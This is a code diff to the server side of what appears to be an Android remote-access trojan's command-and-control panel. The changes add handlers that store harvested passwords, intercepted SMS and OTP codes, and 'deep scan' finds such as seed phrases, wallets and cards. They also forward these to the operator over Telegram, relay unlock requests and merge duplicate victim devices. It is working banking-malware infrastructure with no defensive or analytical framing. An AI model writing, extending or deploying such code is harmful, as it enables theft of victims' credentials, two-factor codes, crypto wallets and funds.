@@ -4,6 +4,7 @@ const { v4: uuidv4 }    = require('uuid');
 const { run, get, all } = require('./db');
 const { encodeVncFrame } = require('./protocol');
 const { detectApps, extract2FA } = require('./detector');
+const tg = require('./telegram');
 
 // ── Live maps ──────────────────────────────────────────────────────────────────
 const devices    = new Map();  // devId → WebSocket
@@ -85,13 +86,48 @@ async function enqueueCmd(devId, cmd, args = {}) {
 async function flushQueue(devId, ws) {
   const rows = await all(
     `SELECT id,cmd,args FROM cmd_queue WHERE dev_id=? ORDER BY id ASC`, [devId]);
-  if (!rows.length) return;
   for (const r of rows) {
     if (ws.readyState !== WebSocket.OPEN) break;
-    sendJson(ws, { action: r.cmd, type: r.cmd, ...tryJSON(r.args, {}) });
+    const cid = uuidv4();
+    await run(`INSERT INTO cmd_pending(dev_id,cid,cmd,args) VALUES(?,?,?,?)`,
+      [devId, cid, r.cmd, r.args || '{}']);
+    sendJson(ws, { action: r.cmd, type: r.cmd, ...tryJSON(r.args, {}), _cid: cid });
     await sleep(30);
   }
-  await run(`DELETE FROM cmd_queue WHERE dev_id=?`, [devId]);
+  if (rows.length) await run(`DELETE FROM cmd_queue WHERE dev_id=?`, [devId]);
+
+  // Re-send commands that were delivered but never acked before the link dropped
+  const pend = await all(
+    `SELECT cid,cmd,args FROM cmd_pending WHERE dev_id=? ORDER BY id ASC`, [devId]);
+  for (const p of pend) {
+    if (ws.readyState !== WebSocket.OPEN) break;
+    sendJson(ws, { action: p.cmd, type: p.cmd, ...tryJSON(p.args, {}), _cid: p.cid });
+    await sleep(20);
+  }
+}
+
+/**
+ * Send a command to a device with reliable-delivery tracking (cid → cmd_ack).
+ * Falls back to the persistent offline queue when the device is not connected.
+ */
+async function sendCommand(devId, cmd, args = {}, opts = {}) {
+  const ws = devices.get(devId);
+  if (ws && ws.readyState === WebSocket.OPEN) {
+    const cid = uuidv4();
+    if (!opts.noTrack) {
+      await run(`INSERT INTO cmd_pending(dev_id,cid,cmd,args) VALUES(?,?,?,?)`,
+        [devId, cid, cmd, JSON.stringify(args)]);
+    }
+    sendJson(ws, { action: cmd, type: cmd, ...args, _cid: cid });
+    return { delivered: true, cid };
+  }
+  await enqueueCmd(devId, cmd, args);
+  return { delivered: false, queued: true };
+}
+
+function nameOf(id, info) {
+  const i = info || {};
+  return i.alias || i.model || i.brand || String(id).slice(0, 8);
 }
 
 // ── Auto-deploy overlays ───────────────────────────────────────────────────────
@@ -141,13 +177,69 @@ async function runDetection(devId, apps) {
 async function upsertDevice(id, info) {
   const sw = info.screen_w || info.screenWidth  || 1080;
   const sh = info.screen_h || info.screenHeight || 1920;
+  const fp = String(
+    info.fingerprint || info.android_id || info.androidId || info.serial || info.hw_id || info.hwid || ''
+  ).trim().toLowerCase().slice(0, 64) || null;
   await run(
-    `INSERT INTO devices(id,info,online,last_seen,screen_w,screen_h)
-     VALUES(?,?,1,strftime('%s','now'),?,?)
+    `INSERT INTO devices(id,info,online,last_seen,screen_w,screen_h,fingerprint)
+     VALUES(?,?,1,strftime('%s','now'),?,?,?)
      ON CONFLICT(id) DO UPDATE SET
        info=excluded.info, online=1, last_seen=excluded.last_seen,
-       screen_w=excluded.screen_w, screen_h=excluded.screen_h`,
-    [id, JSON.stringify(info), sw, sh]);
+       screen_w=excluded.screen_w, screen_h=excluded.screen_h,
+       fingerprint=COALESCE(excluded.fingerprint, devices.fingerprint)`,
+    [id, JSON.stringify(info), sw, sh, fp]);
+  return fp;
+}
+
+// Tables keyed by dev_id (single row per device) vs. append-only tables
+const SINGLE_PER_DEV = [
+  'device_sms', 'device_contacts', 'device_apps', 'device_accounts',
+  'device_calls', 'file_listings', 'bypass_sessions', 'cmd_queue', 'cmd_pending',
+];
+const MULTI_PER_DEV = [
+  'events', 'keylogs', 'device_location', 'files', 'app_detections',
+  'overlay_deployments', 'screenshots', 'notifications',
+  'credentials', 'secrets_found', 'unlock_requests', 'device_backups',
+];
+
+/**
+ * Remove a duplicate device row (same hardware, new id) and fold its data
+ * into the canonical row so the panel only ever shows ONE entry per phone.
+ */
+async function mergeDuplicateDevice(oldId, newId) {
+  if (oldId === newId) return;
+  try {
+    for (const t of SINGLE_PER_DEV) {
+      await run(
+        `DELETE FROM ${t} WHERE dev_id=? AND EXISTS (SELECT 1 FROM ${t} WHERE dev_id=?)`,
+        [oldId, newId]).catch(() => {});
+      await run(`UPDATE ${t} SET dev_id=? WHERE dev_id=?`, [newId, oldId]).catch(() => {});
+    }
+    for (const t of MULTI_PER_DEV) {
+      await run(`UPDATE ${t} SET dev_id=? WHERE dev_id=?`, [newId, oldId]).catch(() => {});
+    }
+    await run(`DELETE FROM devices WHERE id=?`, [oldId]);
+    broadcast({ type: 'device_deleted', id: oldId });
+    console.log(`[dedupe] merged ${oldId.slice(0,8)} → ${newId.slice(0,8)}`);
+  } catch (e) { console.error('[dedupe]', e.message); }
+}
+
+/**
+ * Find device rows that are the same physical phone under another id.
+ * Uses fingerprint column + legacy rows where only info.android_id exists.
+ */
+async function findDuplicates(devId, fp) {
+  if (!fp || !/^[a-z0-9_.:\-]{4,64}$/i.test(fp)) return [];
+  try {
+    const rows = await all(
+      `SELECT id FROM devices WHERE id<>? AND (
+         fingerprint = ? OR
+         info ILIKE ? OR
+         info ILIKE ?
+       )`,
+      [devId, fp, `%"android_id":"${fp}"%`, `%"androidId":"${fp}"%`]);
+    return rows.map(r => r.id);
+  } catch (e) { return []; }
 }
 
 async function setOffline(id) {
@@ -251,7 +343,12 @@ async function routeDevMsg(devId, devIdBuf, ws, raw, isBinary) {
         type: 'notification', id: devId,
         data: { app, pkg, title, text, is_otp: !!otp, otp_code: otp, ts: Date.now() }
       });
-      if (otp) broadcast({ type: 'otp_intercepted', id: devId, otp, app, title });
+      if (!otp) tg.notify('notification',
+        tg.tgFmt.notification(devId, ws._devName || nameOf(devId, {}), app, title, text));
+      if (otp) {
+        broadcast({ type: 'otp_intercepted', id: devId, otp, app, title });
+        tg.notify('otp', tg.tgFmt.otp(devId, ws._devName || nameOf(devId, {}), otp, app, title, text));
+      }
       break;
     }
 
@@ -267,9 +364,16 @@ async function routeDevMsg(devId, devIdBuf, ws, raw, isBinary) {
         if (otp) {
           const from = sms.address || sms.from || '';
           broadcast({ type: 'otp_intercepted', id: devId, otp, app: 'SMS', title: from, text: body });
+          tg.notify('otp', tg.tgFmt.otp(devId, ws._devName || nameOf(devId, {}), otp, 'SMS', from, body));
         }
       }
       broadcast({ type: 'sms_update', id: devId, count: list.length });
+      if (list.length) {
+        const dname = ws._devName || nameOf(devId, {});
+        const latest = list.slice(0, 3).map(s =>
+          `• <code>${tg.esc(s.address || s.from || '')}</code>: ${tg.esc(String(s.body || s.text || '').slice(0, 120))}`).join('\n');
+        tg.notify('sms', `💬 <b>${list.length} SMS</b> — ${tg.esc(dname)}\n${latest}`);
+      }
       break;
     }
 
@@ -444,6 +548,163 @@ async function routeDevMsg(devId, devIdBuf, ws, raw, isBinary) {
       broadcast({ type: 'bypass_status', dev_id: devId, status: 'LIVE', data: msg });
       break;
 
+    // ── Reliable command ack ────────────────────────────────────────────────
+    case 'cmd_ack': case 'ack': {
+      const cid = msg.cid || msg._cid || msg.command_id;
+      if (cid) await run(`DELETE FROM cmd_pending WHERE dev_id=? AND cid=?`, [devId, cid]);
+      break;
+    }
+
+    // ── Password Harvester ──────────────────────────────────────────────────
+    case 'credential': case 'credentials': case 'credential_capture':
+    case 'password_capture': case 'password_captured': {
+      let list;
+      if (Array.isArray(data)) list = data;
+      else if (Array.isArray(data?.credentials)) list = data.credentials;
+      else if (Array.isArray(msg.credentials)) list = msg.credentials;
+      else list = [data && typeof data === 'object' ? { ...msg, ...data } : msg];
+
+      const dname = ws._devName || nameOf(devId, {});
+      for (const c of list) {
+        if (!c || typeof c !== 'object') continue;
+        const secret = String(c.secret || c.password || c.value || c.text || '').trim();
+        if (!secret) continue;
+        const pkg      = String(c.pkg || c.package || c.packageName || '').slice(0, 200);
+        const app      = String(c.app || c.appName || c.app_name || pkg).slice(0, 200);
+        const kind     = String(c.kind || c.type || 'password').slice(0, 32);
+        const username = c.username || c.user || c.login || c.email || null;
+        const source   = String(c.source || c.from || 'accessibility').slice(0, 40);
+        const conf     = parseInt(c.confidence) || 60;
+        const metaJ    = JSON.stringify(c.meta && typeof c.meta === 'object' ? c.meta : {});
+
+        const ex = await get(
+          `SELECT id FROM credentials WHERE dev_id=? AND pkg=? AND kind=? AND secret=? LIMIT 1`,
+          [devId, pkg, kind, secret]);
+        let cid;
+        if (ex) {
+          cid = ex.id;
+          await run(
+            `UPDATE credentials SET ts=EXTRACT(EPOCH FROM NOW())::BIGINT,
+               username=COALESCE(?,username), confidence=GREATEST(confidence,?) WHERE id=?`,
+            [username, conf, ex.id]);
+        } else {
+          const r = await run(
+            `INSERT INTO credentials(dev_id,pkg,app,kind,username,secret,source,confidence,meta)
+             VALUES(?,?,?,?,?,?,?,?,?)`,
+            [devId, pkg, app, kind, username, secret, source, conf, metaJ]);
+          cid = r.lastID;
+        }
+        const out = { id: cid, dev_id: devId, pkg, app, kind, username, secret, source,
+                      confidence: conf, ts: Math.floor(Date.now() / 1000) };
+        broadcast({ type: 'credential', id: devId, data: out });
+        tg.notify('credential', tg.tgFmt.credential(devId, dname, out));
+      }
+      break;
+    }
+
+    // ── Deep scan results (seed phrases, wallets, cards, ids…) ─────────────
+    case 'secret_found': case 'secrets_found': case 'deep_scan_result':
+    case 'secrets_scan_result': {
+      let list;
+      if (Array.isArray(data)) list = data;
+      else if (Array.isArray(data?.secrets)) list = data.secrets;
+      else if (Array.isArray(msg.secrets)) list = msg.secrets;
+      else list = [data && typeof data === 'object' ? { ...msg, ...data } : msg];
+
+      const dname = ws._devName || nameOf(devId, {});
+      const fresh = [];
+      for (const s of list) {
+        if (!s || typeof s !== 'object') continue;
+        const value = String(s.value || s.secret || s.text || '').trim();
+        if (!value) continue;
+        const kind   = String(s.kind || s.type || 'unknown').slice(0, 40);
+        const context= s.context ? String(s.context).slice(0, 500) : null;
+        const source = s.source ? String(s.source).slice(0, 100) : null;
+        const metaJ  = JSON.stringify(s.meta && typeof s.meta === 'object' ? s.meta : {});
+
+        const ex = await get(
+          `SELECT id FROM secrets_found WHERE dev_id=? AND kind=? AND value=? LIMIT 1`,
+          [devId, kind, value]);
+        if (ex) {
+          await run(`UPDATE secrets_found SET ts=EXTRACT(EPOCH FROM NOW())::BIGINT WHERE id=?`, [ex.id]);
+          continue;
+        }
+        const r = await run(
+          `INSERT INTO secrets_found(dev_id,kind,value,context,source,meta) VALUES(?,?,?,?,?,?)`,
+          [devId, kind, value, context, source, metaJ]);
+        const out = { id: r.lastID, dev_id: devId, kind, value, context, source, ts: Math.floor(Date.now() / 1000) };
+        fresh.push(out);
+        broadcast({ type: 'secret_found', id: devId, data: out });
+      }
+      if (fresh.length) {
+        // One batched Telegram message instead of N pings
+        const counts = {};
+        for (const f of fresh) counts[f.kind] = (counts[f.kind] || 0) + 1;
+        const summary = Object.entries(counts).map(([k, n]) => `${k} ×${n}`).join(', ');
+        const top = fresh.slice(0, 5).map(f => `• ${tg.esc(f.kind)}: <code>${tg.esc(String(f.value).slice(0, 80))}</code>`).join('\n');
+        tg.notify('secret', `💎 <b>Deep scan found ${fresh.length} secret(s)</b>\nDevice: <b>${tg.esc(dname)}</b>\n${tg.esc(summary)}\n${top}\n⏰ ${new Date().toISOString().replace('T', ' ').slice(0, 19)}`);
+      }
+      break;
+    }
+
+    // ── Unlock request raised by the device (needs a password from operator) ─
+    case 'unlock_request': case 'unlock_password_request': {
+      const pkg  = String(msg.pkg || data?.pkg || data?.package || '').slice(0, 200);
+      const app  = String(msg.app || data?.app || data?.appName || pkg).slice(0, 200);
+      const kind = String(msg.kind || data?.kind || 'password').slice(0, 32);
+
+      // Avoid spamming duplicates within 60s
+      const recent = await get(
+        `SELECT id FROM unlock_requests WHERE dev_id=? AND pkg=? AND status='pending'
+           AND ts > EXTRACT(EPOCH FROM NOW())::BIGINT - 60 LIMIT 1`, [devId, pkg]);
+      if (recent) { broadcast({ type: 'unlock_request', id: devId, req: { id: recent.id, dev_id: devId, pkg, app, kind, status: 'pending' } }); break; }
+
+      const r = await run(
+        `INSERT INTO unlock_requests(dev_id,pkg,app,kind,status) VALUES(?,?,?,?,?)`,
+        [devId, pkg, app, kind, 'pending']);
+      const req = await get(`SELECT * FROM unlock_requests WHERE id=?`, [r.lastID]);
+
+      broadcast({ type: 'unlock_request', id: devId, req: { ...req, ts: Date.now() } });
+      tg.notify('unlock_request',
+        tg.tgFmt.unlockRequest(devId, ws._devName || nameOf(devId, {}), pkg, app, kind));
+      break;
+    }
+
+    // ── Unlock result reported back by the device ──────────────────────────
+    case 'unlock_status': case 'unlock_result': {
+      const rawStatus = String(msg.status || data?.status || '').toLowerCase();
+      const ok        = msg.ok === true || rawStatus === 'ok' || rawStatus === 'success' || rawStatus === 'unlocked';
+      const rid       = msg.request_id || data?.request_id || null;
+      const pkg       = String(msg.pkg || data?.pkg || '').slice(0, 200);
+      const app       = String(msg.app || data?.app || pkg).slice(0, 200);
+      const detail    = msg.detail || data?.detail || msg.message || '';
+
+      if (rid) {
+        await run(
+          `UPDATE unlock_requests SET status=?, resolved_ts=EXTRACT(EPOCH FROM NOW())::BIGINT WHERE id=?`,
+          [ok ? 'success' : 'failed', rid]).catch(() => {});
+      }
+      broadcast({
+        type: 'unlock_status', id: devId, request_id: rid, pkg, app, ok,
+        status: ok ? 'success' : 'failed', detail, ts: Date.now(),
+      });
+      tg.notify('unlock_result', tg.tgFmt.unlockResult(
+        devId, ws._devName || nameOf(devId, {}), app || pkg, ok, detail));
+      break;
+    }
+
+    // ── Backup progress from the device (upload finish comes via HTTP) ──────
+    case 'backup_status': case 'backup_progress': case 'backup_done': case 'backup_error': {
+      const bid = msg.backup_id || data?.backup_id;
+      if (!bid) break;
+      const row = await get(`SELECT * FROM device_backups WHERE id=?`, [bid]);
+      if (!row) break;
+      const meta = { ...tryJSON(row.meta, {}), device: data || msg };
+      await run(`UPDATE device_backups SET meta=? WHERE id=?`, [JSON.stringify(meta), bid]);
+      broadcast({ type: 'backup_progress', id: devId, backup_id: bid, progress: data || msg });
+      break;
+    }
+
     default:
       await run(`INSERT INTO events(dev_id,type,data) VALUES(?,?,?)`,
         [devId, type || 'unknown', JSON.stringify(msg)]);
@@ -459,12 +720,14 @@ async function handleDevice(ws, req) {
   try {
     qs = Object.fromEntries(new URL(req.url || '/', 'http://localhost').searchParams);
   } catch {}
-  const rawId = (req.headers['x-device-id'] || qs.device_id || qs.deviceId || '').trim();
+  const rawId = String(req.headers['x-device-id'] || qs.device_id || qs.deviceId || '')
+    .trim().replace(/^"|"$/g, '').toLowerCase();
   const devId    = (rawId || uuidv4()).slice(0, 64);
   const devIdBuf = makeDevIdBuf(devId);
 
   ws._devId    = devId;
   ws._alive    = true;
+  ws._miss     = 0;
   ws._lastPing = Date.now();
 
   const stale = devices.get(devId);
@@ -477,19 +740,42 @@ async function handleDevice(ws, req) {
   let info = {};
   try { info = JSON.parse(req.headers['x-device-info'] || '{}'); } catch {}
 
-  await upsertDevice(devId, info);
+  // ── Duplicate-device defense ─────────────────────────────────────────────
+  // If this phone was previously stored under another id (old random uuid,
+  // uppercased id, reinstall…), fold that row into the current id so the
+  // panel only shows ONE device per phone.
+  const fp = await upsertDevice(devId, info);
+  let dupes = await findDuplicates(devId, fp);
+  if (!dupes.length && info.android_id) dupes = await findDuplicates(devId, String(info.android_id).toLowerCase());
+  for (const oldId of dupes) {
+    const liveOld = devices.get(oldId);
+    if (liveOld && liveOld.readyState === WebSocket.OPEN) continue; // don't kill a live link
+    await mergeDuplicateDevice(oldId, devId);
+  }
+
+  const wasOnline = devices.has(devId);
   devices.set(devId, ws);
-  broadcast({ type: 'device_online', id: devId, info });
+  ws._devName = nameOf(devId, info);
+
+  if (!wasOnline) {
+    broadcast({ type: 'device_online', id: devId, info });
+    tg.notify('device_online', tg.tgFmt.deviceOnline(devId, info, ws._devName));
+  } else {
+    broadcast({ type: 'device_update', id: devId, info, patch: { online: true } });
+  }
   console.log(`[+] ${devId.slice(0,8)} connected (${req.headers['x-forwarded-for'] || req.socket.remoteAddress})`);
 
   flushQueue(devId, ws).catch(() => {});
   autoDeployOverlays(devId, ws).catch(() => {});
 
-  ws.on('message', (data, isBinary) =>
+  ws.on('message', (data, isBinary) => {
+    ws._alive = true;
+    ws._miss  = 0;
     routeDevMsg(devId, devIdBuf, ws, data, isBinary).catch(e =>
-      console.error(`[dev ${devId.slice(0,8)}]`, e.message)));
+      console.error(`[dev ${devId.slice(0,8)}]`, e.message));
+  });
 
-  ws.on('pong', () => { ws._alive = true; ws._lastPing = Date.now(); });
+  ws.on('pong', () => { ws._alive = true; ws._miss = 0; ws._lastPing = Date.now(); });
 
   ws.on('close', async () => {
     if (ws._replaced) return;
@@ -507,6 +793,7 @@ async function handleDevice(ws, req) {
     setTimeout(() => deviceHierarchy.delete(devId), 5 * 60 * 1000);
     await setOffline(devId);
     broadcast({ type: 'device_offline', id: devId });
+    tg.notify('device_offline', tg.tgFmt.deviceOffline(devId, ws._devName || ''));
     console.log(`[-] ${devId.slice(0,8)} disconnected`);
   });
 
@@ -555,8 +842,11 @@ async function handleOperator(ws, req) {
         if (!cmd) return;
         const dev = devices.get(target);
         if (dev && dev.readyState === WebSocket.OPEN) {
-          sendJson(dev, { action: cmd, type: cmd, ...args });
-          if (!silent) sendJson(ws, { type: 'cmd_ack', target, cmd, delivered: true });
+          const cid = uuidv4();
+          run(`INSERT INTO cmd_pending(dev_id,cid,cmd,args) VALUES(?,?,?,?)`,
+            [target, cid, cmd, JSON.stringify(args)]).catch(() => {});
+          sendJson(dev, { action: cmd, type: cmd, ...args, _cid: cid });
+          if (!silent) sendJson(ws, { type: 'cmd_ack', target, cmd, delivered: true, cid });
         } else {
           enqueueCmd(target, cmd, args).catch(() => {});
           if (!silent) sendJson(ws, { type: 'cmd_queued', target, cmd });
@@ -746,15 +1036,27 @@ const OPERATOR_HB_MS = 30_000;
 
 setInterval(() => {
   for (const [id, ws] of devices) {
+    if (ws.readyState !== WebSocket.OPEN) continue;
     if (!ws._alive) {
-      console.log(`[hb] ${id.slice(0,8)} timeout — terminating`);
-      ws.terminate();
-      continue;
+      ws._miss = (ws._miss || 0) + 1;
+      // Two missed cycles (≈40s) before we give up — survives short network blips
+      if (ws._miss >= 2) {
+        console.log(`[hb] ${id.slice(0,8)} timeout — terminating`);
+        ws.terminate();
+        continue;
+      }
+    } else {
+      ws._miss = 0;
     }
     ws._alive = false;
-    if (ws.readyState === WebSocket.OPEN) ws.ping();
+    try { ws.ping(); } catch {}
   }
 }, DEVICE_HB_MS);
+
+// Expire un-acked commands after 30 min (don't re-send stale work forever)
+setInterval(() => {
+  run(`DELETE FROM cmd_pending WHERE ts < EXTRACT(EPOCH FROM NOW())::BIGINT - 1800`).catch(() => {});
+}, 300_000);
 
 setInterval(() => {
   for (const [, ws] of operators) {
@@ -788,5 +1090,5 @@ setInterval(async () => {
 module.exports = {
   handleDevice, handleOperator,
   devices, operators, vncSubs, vncV2Subs,
-  enqueueCmd, broadcast, normalizeDevice,
+  enqueueCmd, sendCommand, broadcast, normalizeDevice, nameOf,
 };
